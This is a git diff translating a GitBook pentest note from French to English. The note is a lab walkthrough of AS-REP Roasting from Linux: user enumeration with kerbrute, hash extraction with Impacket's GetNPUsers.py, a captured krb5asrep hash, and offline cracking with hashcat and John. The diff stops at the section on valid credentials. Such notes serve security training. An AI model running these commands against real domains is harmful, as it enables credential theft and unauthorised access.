@@ -1,12 +1,32 @@
 ---
+description: >-
+  Active Directory security notes for AS-REP Roasting from Linux, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
 icon: ticket
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# AS-REP Roasting depuis Linux
+# AS-REP Roasting from Linux
 
-### Création d’une liste d’utilisateurs
+### Creating a list of users
 
-On crée un fichier :
+We create a file:
 
 {% code overflow="wrap" %}
 ```bash
@@ -18,7 +38,7 @@ astrid.niki
 ```
 {% endcode %}
 
-### Vérification avec Kerbrute
+### Verification with Kerbrute
 
 {% code overflow="wrap" %}
 ```bash
@@ -26,7 +46,7 @@ kerbrute userenum -d whoami.local --dc dc01.whoami.local users
 ```
 {% endcode %}
 
-Dans Wireshark, on peut observer que les utilisateurs classiques demandent une préauthentification, tandis que `astrid.niki` peut retourner une réponse exploitable.
+In Wireshark, we can observe that classic users query preauthentication, while `astrid.niki` can return a usable response.
 
 <figure><img src="../../.gitbook/assets/{90DC9C2A-5DC2-4429-B0C8-D66B1D4FE906}.png" alt=""><figcaption></figcaption></figure>
 
@@ -38,11 +58,11 @@ fba3c5e54d99add970100f90d1de4f0838e6dc3338dad6eace2abdb8f808d895c619a11291ca8e1b
 
 <figure><img src="../../.gitbook/assets/{FD219DD9-AE79-4FF9-9A7D-FE382A0FDD36}.png" alt=""><figcaption></figcaption></figure>
 
-### Extraction automatisée avec GetNPUsers
+### Automated mining with GetNPUsers
 
-L’outil `GetNPUsers.py` d’Impacket permet d’automatiser l’AS-REP Roasting.
+Impacket's `GetNPUsers.py` tool automates AS-REP Roasting.
 
-Sans identifiants valides :
+Without valid credentials:
 
 {% code overflow="wrap" %}
 ```bash
@@ -50,12 +70,12 @@ GetNPUsers.py whoami.local/ -dc-ip 172.16.0.100 -users users -format john -outpu
 ```
 {% endcode %}
 
-Cette commande :
+This command:
 
-* lit les utilisateurs depuis le fichier `users` ;
-* contacte le contrôleur de domaine ;
-* récupère les hashes AS-REP des comptes vulnérables ;
-* sauvegarde le résultat au format John.
+* reads users from file `users`;
+* contacts the domain controller;
+* recovers AS-REP hashes from vulnerable accounts;
+* save the result in John format.
 
 <figure><img src="../../.gitbook/assets/{D19780C9-E5A1-4276-B4B9-C422E4CAD6ED}.png" alt=""><figcaption></figcaption></figure>
 
@@ -65,9 +85,9 @@ $krb5asrep$astrid.niki@WHOAMI.LOCAL:bc9843638ed7c638b55662f327b2540f$a8fb4364482
 ```
 {% endcode %}
 
-### Crack avec Hashcat
+### Crack with Hashcat
 
-Pour Hashcat, le mode AS-REP Kerberos est 18200:
+For Hashcat, Kerberos AS-REP mode is 18200:
 
 {% code overflow="wrap" %}
 ```bash
@@ -75,7 +95,7 @@ hashcat -m 18200 hash /usr/share/wordlists/rockyou.txt
 ```
 {% endcode %}
 
-### Crack avec John
+### Crack with John
 
 ```bash
 john --wordlist=/usr/share/wordlists/rockyou.txt asrep2.hash
@@ -83,9 +103,9 @@ john --wordlist=/usr/share/wordlists/rockyou.txt asrep2.hash
 
 <figure><img src="../../.gitbook/assets/{883A4EBA-A2A7-4D26-A1EC-0FDCAB08045C}.png" alt=""><figcaption></figcaption></figure>
 
-### Avec identifiants valides
+### With valid credentials
 
-Si on possède les identifiants d’un utilisateur du domaine, on peut également demander les AS-REP roastables pour les utilisateurs concernés :
+If you have the credentials of a domain user, you can also query roastable AS-REPs for the users concerned:
 
 {% code overflow="wrap" %}
 ```bash
